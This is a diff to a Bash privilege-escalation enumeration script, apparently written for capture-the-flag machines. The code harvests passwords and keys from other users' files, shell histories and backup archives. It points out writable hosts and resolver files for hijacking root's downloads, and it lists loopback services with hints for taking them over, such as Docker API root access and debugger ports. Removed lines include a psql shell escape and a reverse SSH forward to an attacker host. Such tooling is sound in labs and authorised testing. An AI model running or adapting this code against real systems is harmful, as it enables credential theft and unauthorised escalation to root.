+    MYG_RE=$(printf '%s' "$MY_GROUPS" | tr ' ' '|')
+    # shellcheck disable=SC2086
+    OG=$(timeout 15 find /etc /opt /srv /var/www /usr/local /home /boot /var/backups /mnt $EXTRA_ROOTS -xdev -maxdepth 5 \( -type f -o -type d \) \
+        ! -group root ! -perm -o+r -perm -g+r ! -path '*/.cache/*' ! -path '*/node_modules/*' -printf '%g\t%M %u:%g %p\n' 2>/dev/null \
+        | grep -vE "^($MYG_RE|shadow|adm|ssl-cert|mail|utmp|tty|disk|crontab|messagebus|systemd-journal|systemd-network|systemd-resolve|polkitd|_ssh|ssh|syslog|lp|dip|root|nogroup|daemon|Debian-exim|postfix|postdrop|bind|ntp|mlocate|plocate|lpadmin|sasl|[0-9]+)	" \
+        | awk -F'\t' '{ c[$1]++; if (c[$1] <= 3) print }' | head -24)
+    if [ -n "$OG" ]; then
+        OG_OUT=""
+        for og in $(printf '%s\n' "$OG" | cut -f1 | sort -u | head -8); do
+            ogid=$(awk -F: -v g="$og" '$1==g {print $3}' /etc/group 2>/dev/null)
+            ogm=$( { awk -F: -v g="$og" '$1==g {print $4}' /etc/group 2>/dev/null | tr ',' '\n'; awk -F: -v i="$ogid" '$4==i {print $1}' /etc/passwd 2>/dev/null; } | grep -v '^$' | sort -u | tr '\n' ' ')
+            OG_OUT="${OG_OUT}group $og  (members: ${ogm:-none listed})
+$(printf '%s\n' "$OG" | awk -F'\t' -v g="$og" '$1==g {print "    " $2}')
+"
+        done
+        add_finding INFO "Files guarded by a group you are not in" \
+            "$OG_OUT
+Becoming one of the listed members opens these. Where a service account is the member, the
+service is the way to it." \
+            "getent group $(printf '%s\n' "$OG" | cut -f1 | sort -u | head -4 | tr '\n' ' ')"
+    fi
+fi
+
+# ===================== NAME RESOLUTION FILES =======================
+if [ "$IS_ROOT" -eq 0 ]; then
+    for nf in /etc/hosts /etc/resolv.conf /etc/nsswitch.conf; do
+        nw=$(why_writable "$nf") || continue
+        add_finding HIGH "You can change name resolution: $nf" \
+            "$nf: $nw
+A privileged job that fetches from a host name (curl/wget piped into a shell, a package or
+update source, a mount, an API call) can be pointed at an address you control.
+Look for such jobs among the root-run scripts and cron entries." \
+            "ls -l $nf
+grep -rnE 'curl|wget|https?://' /etc/cron* /usr/local/bin /opt 2>/dev/null | head -20"
+    done
+fi
+
+# ========================= D-BUS POLICY ============================
+# A policy file decides which account may call which methods of a service
+# on the system bus. Those services usually run as root.
+if [ "$IS_ROOT" -eq 0 ]; then
+    for df in /etc/dbus-1/system.d/*.conf /usr/share/dbus-1/system.d/*.conf /usr/local/share/dbus-1/system.d/*.conf; do
+        [ -f "$df" ] && [ -r "$df" ] || continue
+        is_packaged "$df" && continue
+        dl=$(grep -nE '<policy|<allow|<deny' "$df" 2>/dev/null | head -12 | cut -c1-160)
+        [ -n "$dl" ] || continue
+        dsev=MED
+        grep -qE "policy[[:space:]]+user=\"$ME\"|policy[[:space:]]+context=\"default\"" "$df" 2>/dev/null && grep -qE '<allow' "$df" 2>/dev/null && dsev=HIGH
+        for g in $MY_GROUPS; do grep -q "policy[[:space:]]*group=\"$g\"" "$df" 2>/dev/null && dsev=HIGH; done
+        dname=$(grep -oE '(own|send_destination)="[^"]+"' "$df" 2>/dev/null | head -1 | cut -d'"' -f2)
+        dsvc=$(grep -lsF -- "$dname" /usr/share/dbus-1/system-services/* /etc/dbus-1/system-services/* 2>/dev/null | head -1)
+        add_finding "$dsev" "D-Bus system policy added by hand: $df" \
+            "$(printf '%s\n' "$dl" | sed 's/^/  /')${dsvc:+
+service: $(grep -hE '^(Exec|User)=' "$dsvc" 2>/dev/null | tr '\n' ' ')}
+The policy names who may talk to this bus service. If that is you, or an account you can
+become, the methods it offers are run by the service's account, usually root: read what
+the service does with its arguments." \
+            "cat $df
+busctl list 2>/dev/null | grep -F '${dname:-xxx}'"
+    done
+fi
+
+# ============== PASSWORDS TYPED AT THE SHELL PROMPT ================
+# A password typed when the prompt had already returned lands in the
+# history as if it were a command, right after su / sudo / ssh.
+for hf in "$HOME"/.bash_history "$HOME"/.zsh_history "$HOME"/.ash_history "$HOME"/.sh_history /home/*/.bash_history /home/*/.zsh_history /root/.bash_history; do
+    [ -f "$hf" ] && [ -r "$hf" ] && [ -s "$hf" ] || continue
+    case "$HIST_DONE" in *" $hf "*) continue ;; esac
+    HIST_DONE="$HIST_DONE $hf "
+    hp=$(awk '{ line = $0; sub(/^: [0-9]+:[0-9]+;/, "", line) }
+        prev ~ /^(su|sudo|ssh|mysql|passwd|scp|ftp|telnet|psql|su -|sudo -i|sudo su|sudo -s)( |$)/ && line !~ / / && length(line) >= 6 && line !~ /^[a-z\/.-]+$/ {
+            print NR ": " line "    <- typed right after: " prev }
+        { prev = line }' "$hf" 2>/dev/null | head -4)
+    [ -n "$hp" ] || continue
+    add_finding HIGH "Possible password typed at the shell prompt: $hf" \
+        "$(printf '%s\n' "$hp" | cut -c1-170 | sed 's/^/  /')
+A single word that is not a command, entered right after su/sudo/ssh: most likely the password
+for that command, typed after the prompt had already given up.
+$(reuse_hint)" \
+        "cat $hf"
+done
+
+# ============= CUSTOM SCRIPTS THAT ROOT RUNS: READ THEM ============
+if [ "$IS_ROOT" -eq 0 ] && [ -n "$CUSTOM_ROOT_SCRIPTS" ]; then
+    add_finding MED "Custom scripts that root runs (nothing in them is writable by you, but read the logic)" \
+        "$(printf '%s' "$CUSTOM_ROOT_SCRIPTS" | head -60)
+Paths they use that you can write are reported separately. What remains is logic: an archive
+unpacked from a shared directory, a file made as one user and then used as root, a pause
+between creating and using a file, a download piped into a shell, a wildcard." \
+        "$(printf '%s' "$CUSTOM_ROOT_SCRIPTS" | grep -v '^  ' | head -3 | awk '{print "cat " $1}')"
+fi
+
 # ====================== BACKUPS / INTERESTING ======================
 BACKUPS=$(timeout 20 find /opt /srv /tmp /var/backups /backup /backups /home -maxdepth 4 \
     -type f -size +0c \( -name "*.zip" -o -name "*.tar*" -o -name "*.gz" -o -name "*.bz2" \
     -o -name "*.bak" -o -name "*.old" -o -name "*.backup" -o -name "*.sql" \
-    -o -name "*.db" -o -name "*.sqlite" -o -name "*.kdbx" \) -readable 2>/dev/null | head -20)
+    -o -name "*.db" -o -name "*.sqlite" -o -name "*.kdbx" \) -readable 2>/dev/null \
+    | grep -vE '^/var/backups/(dpkg\.|apt\.extended_states|alternatives\.tar)|^/tmp/gtfo\.' | head -20)
 if [ -n "$BACKUPS" ]; then
     DETAIL=""
     while IFS= read -r bf; do
@@ -3184,85 +5587,248 @@ if [ -n "$BACKUPS" ]; then
         DETAIL="${DETAIL}  $bf  [$(ls -lh "$bf" 2>/dev/null | awk '{print $5}')]  $(file -b "$bf" 2>/dev/null | cut -c1-45)
 "
     done <<< "$BACKUPS"
+    BK_N=0
+    while IFS= read -r bf; do
+        [ -n "$bf" ] && [ "$BK_N" -lt 5 ] || continue
+        bnames=""
+        case "$(file -b "$bf" 2>/dev/null)" in
+            *tar*|*gzip*|*bzip2*|*XZ*) bnames=$(timeout 6 tar tf "$bf" 2>/dev/null) ;;
+            *Zip*) bnames=$(timeout 6 unzip -Z1 "$bf" 2>/dev/null) ;;
+            *text*|*script*)
+                bh=$(grep -inE "$CRED_RE" "$bf" 2>/dev/null | grep -vEi "$NOISE_RE" | head -3 | cut -c1-170)
+                if [ -n "$bh" ]; then
+                    BK_N=$((BK_N + 1))
+                    add_finding HIGH "Credentials in backup file $bf" "$(printf '%s\n' "$bh" | sed 's/^/  /')
+$(reuse_hint)" "cat $bf"
+                fi
+                continue ;;
+        esac
+        bsens=$(printf '%s\n' "$bnames" | grep -E '(^|/)(id_(rsa|ed25519|ecdsa|dsa)[^/]*|\.ssh/.*|shadow[^/]*|\.bash_history|\.env[^/]*|wp-config\.php|\.git-credentials|\.pgpass|\.my\.cnf|[^/]*\.kdbx|authorized_keys|credentials[^/]*|secrets?\.[^/]*|[^/]*\.pem|[^/]*\.key|sudoers)$' | head -8)
+        [ -n "$bsens" ] || continue
+        BK_N=$((BK_N + 1))
+        add_finding HIGH "Backup archive with sensitive files inside: $bf" \
+            "$(ls -l "$bf" 2>/dev/null)
+contains:
+$(printf '%s\n' "$bsens" | sed 's/^/  /')
+A readable archive hands over files you could not read in place (keys, hashes, history, configs)." \
+            "tar tf $bf 2>/dev/null || unzip -l $bf"
+    done <<< "$BACKUPS"
     FIRST=$(echo "$BACKUPS" | head -1)
     add_finding MED "Readable backup files / archives" \
         "$(printf '%s' "$DETAIL" | sed 's/^  //' | cap_list 10)" \
-        "mkdir -p /tmp/ex && cd /tmp/ex
-# pick the right one:
-tar xf $FIRST    # or: unzip $FIRST
-grep -rniE 'passw|secret|token' /tmp/ex | head -20"
+        "# look before unpacking:
+$(case "$(file -b "$FIRST" 2>/dev/null)" in
+    *text*|*script*|*JSON*|*XML*) printf "grep -niE 'passw|secret|token|key' %s | head -20" "$FIRST" ;;
+    *Zip*)   printf 'unzip -l %s' "$FIRST" ;;
+    *gzip*|*bzip2*|*XZ*|*tar*) case "$FIRST" in
+                 *.tar*|*.tgz|*.tbz*) printf 'tar tf %s | head -40' "$FIRST" ;;
+                 *) printf 'zcat %s 2>/dev/null | head -40   # or: tar tf %s' "$FIRST" "$FIRST" ;;
+             esac ;;
+    *SQLite*) printf 'sqlite3 %s .tables' "$FIRST" ;;
+    *)       printf 'file %s' "$FIRST" ;;
+esac)"
 fi
 
-OTHER_HOME=$(timeout 15 find /home -readable -not -user "$ME" -type f \
-    -not -path "*/snap/*" -not -path "*/.cache/*" -not -path "*/.local/*" \
-    -not -path "*/.git/*" -not -path "*/node_modules/*" -not -name "*.sample" \
-    2>/dev/null | head -20)
-[ -n "$OTHER_HOME" ] && add_finding MED "Readable files in other users' home dirs" \
-    "$(echo "$OTHER_HOME" | cap_list 10)" ""
-
+# Other users' files you can read: group them per home, interesting first,
+# and look inside the small text ones instead of only naming them.
+OTHER_HOME=$(timeout 15 find /home /root -xdev -readable -not -user "$ME" -type f \
+    -not -path "$HOME/*" -not -path "*/snap/*" -not -path "*/.cache/*" -not -path "*/.local/lib/*" \
+    -not -path "*/.git/*" -not -path "*/node_modules/*" -not -name "*.sample" -not -path "*/.npm/*" \
+    -not -path "*/site-packages/*" -not -path "*/.cargo/*" -not -path "*/.rustup/*" -not -path "*/go/pkg/*" \
+    2>/dev/null | head -400)
+if [ -n "$OTHER_HOME" ]; then
+    OH_RANKED=$(printf '%s\n' "$OTHER_HOME" | awk '{
+        s = 5; f = $0; n = split(f, a, "/"); b = a[n]
+        if (b ~ /^(user|root|flag)\.txt$/) s = 0
+        else if (b ~ /(history|_history)$|^\.viminfo$|^\.lesshst$|^\.python_history$/) s = 1
+        else if (b ~ /^id_|\.pem$|\.key$|\.kdbx$|\.ovpn$|\.gpg$|authorized_keys|\.git-credentials|\.netrc|\.pgpass|\.my\.cnf|\.env|credentials|secret|passw|token/) s = 1
+        else if (b ~ /\.(txt|md|log|sql|csv|json|ya?ml|xml|conf|cfg|ini|sh|py|php|js|rb|pl|bak|old|zip|tar|gz|db|sqlite|doc|docx|xls|xlsx|pdf|wav|mp3|png|jpg|pcap|pcapng)$/) s = 2
+        else if (b !~ /^\./) s = 3
+        else if (b ~ /^\.(bashrc|profile|bash_logout|zshrc|bash_profile)$/) s = 9
+        print s "\t" f }' | sort -n -k1,1 -s | cut -f2-)
+    add_finding MED "Readable files in other users' home dirs" \
+        "$(printf '%s\n' "$OH_RANKED" | cap_list 18)
+Ordered by how likely they matter: flags and histories, keys and credential files, notes and
+documents, then the rest. Shell start-up files come last." \
+        "ls -laR $(printf '%s\n' "$OH_RANKED" | head -1 | awk -F/ '{print "/" $2 "/" $3}') 2>/dev/null | head -60"
+    OH_N=0
+    while IFS= read -r of; do
+        [ -n "$of" ] && [ "$OH_N" -lt 6 ] || continue
+        case "$of" in *.bashrc|*.profile|*.bash_logout|*.zshrc) continue ;; esac
+        [ "$(stat -c %s "$of" 2>/dev/null || echo 999999999)" -lt 300000 ] 2>/dev/null || continue
+        grep -Iq . "$of" 2>/dev/null || continue
+        case "$of" in
+            *history|*.viminfo|*.lesshst)
+                oh=$(grep -nE '(^|[[:space:]])(sudo|su|ssh|sshpass|mysql|psql|mongo|redis-cli|curl|wget|ftp|scp|rsync|openssl|htpasswd|useradd|chpasswd|passwd|export|echo|zip|7z|gpg|docker|kubectl|git clone|ansible)[[:space:]]' "$of" 2>/dev/null | head -8 | cut -c1-170)
+                [ -n "$oh" ] || continue
+                OH_N=$((OH_N + 1))
+                add_finding HIGH "Readable shell history of another user: $of" \
+                    "$(printf '%s\n' "$oh" | sed 's/^/  /')
+Commands another user typed: passwords on command lines, hosts they log in to, how jobs are run." "cat $of"
+                continue ;;
+        esac
+        printf '%s\n' "$CRED_FILES" | grep -qxF -- "$of" && continue
+        case "$of" in *.py|*.sh|*.js|*.php|*.rb|*.pl|*.go|*.java|*.ts|*.sage|*.c) ohre="$CODE_CRED_RE" ;; *) ohre="$CRED_RE" ;; esac
+        oh=$(grep -inE "$ohre" "$of" 2>/dev/null | grep -vEi "$NOISE_RE" | head -4 | cut -c1-170)
+        [ -n "$oh" ] || continue
+        OH_N=$((OH_N + 1))
+        add_finding HIGH "Credentials in another user's file: $of" \
+            "$(printf '%s\n' "$oh" | sed 's/^/  /')
+$(reuse_hint)" "cat $of"
+    done <<< "$OH_RANKED"
+fi
+# your own home: notes, dotfiles and app data are where earlier passwords sit
+if [ "$IS_ROOT" -eq 0 ] && [ -d "$HOME" ]; then
+    OWN_N=0
+    while IFS= read -r of; do
+        [ -n "$of" ] && [ "$OWN_N" -lt 5 ] || continue
+        case "$CRED_FILES" in *"$of"*) continue ;; esac
+        grep -Iq . "$of" 2>/dev/null || continue
+        case "$of" in *.py|*.sh|*.js|*.php|*.rb|*.pl) ore="$CODE_CRED_RE" ;; *) ore="$CRED_RE" ;; esac
+        oh=$(grep -inE "$ore" "$of" 2>/dev/null | grep -vEi "$NOISE_RE" | head -4 | cut -c1-170)
+        [ -n "$oh" ] || continue
+        OWN_N=$((OWN_N + 1))
+        add_finding HIGH "Credentials in a file in your own home: $of" \
+            "$(printf '%s\n' "$oh" | sed 's/^/  /')
+$(reuse_hint)" "cat $of"
+    done < <(timeout 10 find "$HOME" -maxdepth 5 -xdev -type f -readable -size +0 -size -300k \
+        ! -path '*/.cache/*' ! -path '*/node_modules/*' ! -path '*/.git/*' ! -path '*/.local/lib/*' ! -path '*/site-packages/*' \
+        ! -path '*/.npm/*' ! -path '*/.cargo/*' ! -path '*/.rustup/*' ! -name '.bashrc' ! -name '.profile' ! -name '.bash_logout' \
+        ! -name '*history' -printf '%T@ %p\n' 2>/dev/null | sort -rn | cut -d' ' -f2- | head -120)
+fi
 OPT_DIRS=""
 for ndd in /opt /srv; do
     [ -d "$ndd" ] || continue
-    for subdir in "$ndd"/*/; do
+    for subdir in "$ndd"/*/ "$ndd"/.[!.]*/; do
         [ -d "$subdir" ] || continue
         [ -n "$(ls -A "$subdir" 2>/dev/null)" ] || continue
-        OPT_DIRS="${OPT_DIRS}  ${subdir%/}  ($(ls -ld "$subdir" 2>/dev/null | awk '{print $1, $3":"$4}'))
+        sd=${subdir%/}
+        # unusual first: yours to write, not root's, hidden, or changed recently
+        orank=5
+        [ -n "$(find "$sd" -maxdepth 0 -mtime -30 2>/dev/null)" ] && orank=3
+        case "${sd##*/}" in .*) orank=2 ;; esac
+        [ -O "$sd" ] || [ -n "$(find "$sd" -maxdepth 0 ! -user root 2>/dev/null)" ] && orank=1
+        [ -w "$sd" ] && orank=0
+        OPT_DIRS="${OPT_DIRS}$orank	$sd  ($(ls -ld "$sd" 2>/dev/null | awk '{print $1, $3":"$4}'))$([ -w "$sd" ] && printf '  <- writable by you')
 "
     done
 done
 [ -n "$OPT_DIRS" ] && add_finding INFO "Non-default directories in /opt, /srv" \
-    "$(printf '%s' "$OPT_DIRS" | sed 's/^  //' | cap_list 8)" \
+    "$(printf '%s' "$OPT_DIRS" | sort -n -k1,1 -s | cut -f2- | cap_list 12)
+Applications installed by hand live here. Writable, non-root-owned, hidden and recently
+changed ones are listed first." \
     "ls -la /opt /srv 2>/dev/null"
 
 # ======================= INTERNAL SERVICES =========================
-if command -v ss &>/dev/null; then
-    # -H is missing on older iproute2 (CentOS 7), so strip the header by hand.
-    if ss -tlnH >/dev/null 2>&1; then
-        SS_RAW=$(ss -tlnH 2>/dev/null)
-    else
-        SS_RAW=$(ss -tln 2>/dev/null | tail -n +2)
+# Who listens, and as whom. The kernel table gives the owning uid, which
+# matters more than the port number: an unknown service owned by root is a
+# bigger lead than a known one owned by nobody.
+port_name() {
+    case "$1" in
+        3306) printf 'MySQL/MariaDB' ;; 5432) printf 'PostgreSQL' ;; 6379) printf 'Redis' ;; 27017) printf 'MongoDB' ;;
+        11211) printf 'Memcached' ;; 9200) printf 'Elasticsearch' ;; 5984) printf 'CouchDB' ;; 8086) printf 'InfluxDB' ;;
+        7474) printf 'Neo4j' ;; 2375|2376) printf 'Docker API' ;; 9222) printf 'Chrome DevTools debugger' ;;
+        9229) printf 'Node.js inspector' ;; 5005|8000) printf 'debug/dev HTTP' ;; 2379|2380) printf 'etcd' ;;
+        8500|8501) printf 'Consul' ;; 8200) printf 'Vault' ;; 2181) printf 'ZooKeeper' ;; 19999) printf 'Netdata' ;;
+        631) printf 'CUPS' ;; 25|587) printf 'SMTP' ;; 53) printf 'DNS' ;; 22) printf 'SSH' ;; 873) printf 'rsync' ;;
+        5900|5901|5902) printf 'VNC' ;; 5672) printf 'AMQP' ;; 15672) printf 'RabbitMQ management' ;; 1883) printf 'MQTT' ;;
+        7687) printf 'Neo4j Bolt' ;; 10250) printf 'kubelet API' ;; 10255) printf 'kubelet read-only API' ;; 6443) printf 'Kubernetes API' ;;
+        8065) printf 'Mattermost' ;; 8009) printf 'Tomcat AJP' ;; 3128) printf 'Squid proxy' ;; 1433) printf 'MSSQL' ;; 8089) printf 'Splunk management' ;;
+        8983) printf 'Solr' ;; 10000) printf 'Webmin' ;; 4369) printf 'Erlang epmd' ;; 389|636) printf 'LDAP' ;;
+        21) printf 'FTP' ;; 23) printf 'Telnet' ;; 111) printf 'rpcbind' ;; 2049) printf 'NFS' ;; 139|445) printf 'SMB' ;;
+        161) printf 'SNMP' ;; 3389) printf 'RDP' ;; 6000|6001) printf 'X11' ;; 9000) printf 'PHP-FPM or HTTP' ;;
+        80|443|3000|5000|8080|8081|8088|8443|8888|9090|9091|8001|8008|8090|4000|4200|5601|7000|7001|8161|9443) printf 'HTTP' ;;
+        *) return 1 ;;
+    esac
+}
+LISTEN=$( { awk '$4=="0A" {print $2, $8}' /proc/net/tcp 2>/dev/null
+            awk '$4=="0A" {print $2, $8}' /proc/net/tcp6 2>/dev/null; } | while read -r la luid; do
+    lip=${la%:*}; lport=$((16#${la##*:}))
+    case "$lip" in
+        0100007F|00000000000000000000000001000000|0000000000000000FFFF00000100007F) lscope=lo ;;
+        *) lscope=any ;;
+    esac
+    printf '%s %s %s\n' "$lport" "$luid" "$lscope"
+done | sort -un -k1,1)
+if [ -z "$LISTEN" ]; then
+    # no kernel table: fall back to ss / netstat, owner unknown
+    LISTEN=$( { ss -tln 2>/dev/null | tail -n +2 | awk '{print $4}'; netstat -tln 2>/dev/null | awk '/^tcp/ {print $4}'; } \
+        | awk '{ n = split($0, a, ":"); p = a[n]; s = ($0 ~ /^(127\.|\[::1\]|localhost|::1)/) ? "lo" : "any"; if (p ~ /^[0-9]+$/) print p, "?", s }' | sort -un -k1,1)
+fi
+PS_LISTEN=$(ps -eo user=,args= 2>/dev/null | grep -vE '^[^ ]+ +\[|gtfo-check' | cut -c1-200)
+PORT_N=0
+PORT_REST=""
+PORT_PUBLIC=""
+while read -r port puid pscope; do
+    [ -n "$port" ] || continue
+    pown=$(awk -F: -v u="$puid" '$3==u {print $1; exit}' /etc/passwd 2>/dev/null); [ -n "$pown" ] || pown="uid $puid"
+    pname=$(port_name "$port") || pname=""
+    pproc=$(printf '%s\n' "$PS_LISTEN" | grep -E "(^|[^0-9.])$port([^0-9]|\$)" | head -1 | cut -c1-150)
+    if [ "$pscope" != lo ]; then
+        PORT_PUBLIC="${PORT_PUBLIC}$port  ${pname:-unknown}  owner: $pown${pproc:+  ($pproc)}
+"
+        continue
     fi
-    LOCAL_PORTS=$(printf '%s\n' "$SS_RAW" | awk '{print $4}' \
-        | grep -E '^(127\.0\.0\.1|\[::1\]|localhost)' | sed 's/.*://' | sort -un)
-    for port in $LOCAL_PORTS; do
-        [ -n "$port" ] || continue
-        case "$port" in
-            3306) add_finding MED "MySQL on 127.0.0.1:3306 (internal only)" \
-                "Often root/no password on lab boxes" \
-                "mysql -u root -h 127.0.0.1 -P 3306
-# if that works:
-mysql -u root -h 127.0.0.1 -e 'select user,host,authentication_string from mysql.user;'" ;;
-            5432) add_finding MED "PostgreSQL on 127.0.0.1:5432 (internal only)" "" \
-                "psql -h 127.0.0.1 -U postgres
-# then:  \\! /bin/sh" ;;
-            6379) add_finding HIGH "Redis on 127.0.0.1:6379 (internal only)" \
-                "Usually unauthenticated — can write files as the redis user" \
-                "redis-cli -h 127.0.0.1
-INFO
-CONFIG GET dir" ;;
-            27017) add_finding MED "MongoDB on 127.0.0.1:27017 (internal only)" "" \
-                "mongo 127.0.0.1:27017
-show dbs" ;;
-            11211) add_finding MED "Memcached on 127.0.0.1:11211 (internal only)" "" \
-                "printf 'stats\r\n' | nc 127.0.0.1 11211" ;;
-            9200) add_finding MED "Elasticsearch on 127.0.0.1:9200 (internal only)" "" \
-                "curl -s http://127.0.0.1:9200/_cat/indices" ;;
-            8080|8443|8000|8888|5000|3000) add_finding MED "HTTP service on 127.0.0.1:$port (internal only)" \
-                "Not reachable externally — pivot through it" \
-                "curl -si http://127.0.0.1:$port/ | head -30
-# port-forward to your box:
-ssh -R $port:127.0.0.1:$port user@$LHOST" ;;
-            22|25|53|631|5939) : ;;
-            *) add_finding INFO "Unidentified internal service on 127.0.0.1:$port" "" \
-                "curl -si http://127.0.0.1:$port/ | head -20" ;;
-        esac
-    done
+    case "$port" in 22|53) continue ;; esac
+    pline="owner: $pown${pproc:+
+process: $pproc}"
+    phttp=0
+    case "$pname" in *HTTP*) phttp=1 ;; esac
+    printf '%s\n' "$pproc" | grep -qiE 'http|gunicorn|uvicorn|flask|node|php -S|nginx|apache|java|ruby|rails|django|werkzeug' && phttp=1
+    if [ "$phttp" -eq 1 ]; then
+        phint="curl -si http://127.0.0.1:$port/ | head -30"
+    else
+        phint="nc -nv 127.0.0.1 $port   # see what answers"
+    fi
+    phint="$phint
+# to reach it from your own machine:
+ssh -L $port:127.0.0.1:$port <user>@<this-host>"
+    psev=INFO
+    [ "$puid" = 0 ] && psev=MED
+    pwhy="Only reachable from the box itself. Services behind loopback are often left without
+authentication or unpatched because nobody outside can reach them."
+    case "$port" in
+        3306) psev=MED; pwhy="Internal database. Use credentials found in configs or process arguments; try the
+application's own account before root."; phint="mysql -h 127.0.0.1 -P 3306 -u <user> -p
+mysql -h 127.0.0.1 -u <user> -p -e 'select user,host,authentication_string from mysql.user;'" ;;
+        5432) psev=MED; pwhy="Internal database. Use credentials found in configs or process arguments."; phint="psql -h 127.0.0.1 -U <user> -W" ;;
+        6379) psev=HIGH; pwhy="Redis can write files as the account it runs as. $(if grep -qsE '^[[:space:]]*requirepass[[:space:]]' /etc/redis/*.conf 2>/dev/null; then printf 'requirepass is set in the readable config, so the password is there.'; else printf 'It is often left without a password.'; fi)"; phint="redis-cli -h 127.0.0.1 INFO
+redis-cli -h 127.0.0.1 CONFIG GET dir" ;;
+        27017) psev=MED; pwhy="Internal database, often without authentication."; phint="mongosh 127.0.0.1:27017 --eval 'db.adminCommand({listDatabases:1})' 2>/dev/null || mongo 127.0.0.1:27017" ;;
+        11211) psev=MED; phint="printf 'stats\r\n' | nc 127.0.0.1 11211" ;;
+        9200) psev=MED; phint="curl -s http://127.0.0.1:9200/_cat/indices" ;;
+        2375|2376) psev=CRIT; pwhy="The Docker API without TLS client auth is the same as the docker socket: root on the host."; phint="curl -s http://127.0.0.1:$port/version
+docker -H tcp://127.0.0.1:$port ps" ;;
+        9222|9229|5005) psev=HIGH; pwhy="A debugger port: whoever connects runs code as the owner of the process ($pown)."; phint="curl -s http://127.0.0.1:$port/json 2>/dev/null | head -20" ;;
+        2379|8500|8200|2181) psev=MED; pwhy="Configuration/secret store. Often readable without authentication from loopback." ;;
+        631) psev=INFO; pwhy="CUPS web interface. The scheduler runs as root; members of lpadmin can reconfigure it." ;;
+        25|587) psev=INFO ;;
+    esac
+    [ "$puid" = 0 ] && [ "$psev" = INFO ] && case "$port" in 25|587|631) ;; *) psev=MED ;; esac
+    if [ "$PORT_N" -ge 12 ]; then
+        PORT_REST="${PORT_REST}$port  ${pname:-unknown}  owner: $pown
+"
+        continue
+    fi
+    PORT_N=$((PORT_N + 1))
+    ptitle="${pname:-Unidentified service}"
+    [ -n "$pproc" ] && [ -n "$pname" ] && case "$port" in 3306|5432|6379|27017|11211|22|25|631) ;; *) ptitle="$pname (guessed from the port number)" ;; esac
+    add_finding "$psev" "$ptitle on 127.0.0.1:$port, running as $pown" \
+        "$pline
+$pwhy" "$phint"
+done <<< "$LISTEN"
+[ -n "$PORT_REST" ] && add_finding INFO "More loopback-only listeners" "$(printf '%s' "$PORT_REST" | cap_list 15)" ""
+if [ -n "$PORT_PUBLIC" ]; then
+    add_finding INFO "Services listening on all interfaces (owner and process)" \
+        "$(printf '%s' "$PORT_PUBLIC" | cap_list 15)
+Reachable from outside too. Listed for the owner: a network service running as root or as
+another user is a way to that account if it has a flaw or weak credentials." ""
 fi
 
 # ======================= RECENTLY MODIFIED =========================
 RECENT=$(timeout 20 find /opt /srv /home /var/www /usr/local /tmp -mmin -4320 -type f \
     -not -path "*/.cache/*" -not -path "*/.git/*" -not -path "*/node_modules/*" \
-    2>/dev/null | head -15)
+    -not -path '/tmp/gtfo.*' -not -name '.X*-lock' -not -name "$SELF_NAME" -not -name '*.pid' 2>/dev/null | head -15)
 [ -n "$RECENT" ] && add_finding INFO "Recently modified files (last 3 days)" \
     "$(echo "$RECENT" | cap_list 10)" ""
 
@@ -3321,8 +5887,8 @@ done < <(sort -t'|' -k1,1n -k3,3 "$FINDINGS")
 
 # ---------------- copy-paste block: commands only ----------------
 HAS_CMDS=$(while IFS='|' read -r n sev t64 d64 c64; do
-    [ -n "$(_unb64 "$c64")" ] && echo x
-done < <(sort -t'|' -k1,1n "$FINDINGS") | head -1)
+    [ -n "$(_unb64 "$c64")" ] && { echo x; break; }
+done < "$FINDINGS")
 
 if [ -n "$HAS_CMDS" ]; then
     echo ""
